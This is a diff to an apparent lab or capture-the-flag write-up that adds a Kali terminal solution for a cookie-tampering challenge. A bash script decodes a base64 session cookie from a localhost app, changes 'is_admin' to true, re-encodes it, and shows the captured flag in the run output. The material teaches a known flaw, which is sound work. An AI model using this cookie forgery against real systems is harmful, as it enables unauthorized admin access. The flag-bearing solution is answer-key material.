@@ -142,6 +142,38 @@ cookie: eyJ1c2VyIjogImd1ZXN0IiwgImlzX2FkbWluIjogZmFsc2V9
 
 **Why it works:** The server stored authorization state on the client and trusted it back without any integrity check. base64 is a transport encoding, not protection.
 
+### Kali terminal solution
+
+The same lab challenge solved from a Kali Linux terminal with standard tools (verified: the script below is run by `run_all.py` and must print the flag, see `RESULTS.md`).
+
+<!-- BEGIN demo-kali s07 -->
+_File: `challenges/web/scripts/lab/solves/s07_cookie.sh` (run from `solves/`)_
+
+```bash
+#!/usr/bin/env bash
+# 07 Cookie tampering from a Kali terminal: grab the cookie with curl -c, base64 -d, edit with sed, re-encode.
+set -eu            # (no pipefail: `cmd | head` would abort on SIGPIPE)
+T=http://localhost:5000
+curl -s -c /tmp/wk/w07.jar $T/cookie/login >/dev/null
+raw=$(awk '$6=="session_data"{print $7}' /tmp/wk/w07.jar | tr -d '"')
+echo "[*] cookie: $raw -> $(echo "$raw" | base64 -d)"
+forged=$(echo "$raw" | base64 -d | sed 's/"is_admin": false/"is_admin": true/' | base64 -w0)
+curl -s -b "session_data=$forged" $T/cookie/dashboard | tee /tmp/wk/w07 | head -3
+echo "[+] FLAG: $(grep -ao 'FLAG{[^}]*}' /tmp/wk/w07 | head -1)"
+```
+<!-- END demo-kali s07 -->
+
+Output of the verified run:
+
+<!-- BEGIN demo-kali-output s07 -->
+```text
+$ bash solves/s07_cookie.sh
+[*] cookie: eyJ1c2VyIjogImd1ZXN0IiwgImlzX2FkbWluIjogZmFsc2V9 -> {"user": "guest", "is_admin": false}
+Welcome admin guest: FLAG{unsigned_cookies_are_suggestions}
+[+] FLAG: FLAG{unsigned_cookies_are_suggestions}
+```
+<!-- END demo-kali-output s07 -->
+
 ## Troubleshooting and advanced approaches
 
 ### Common mistakes and dead ends
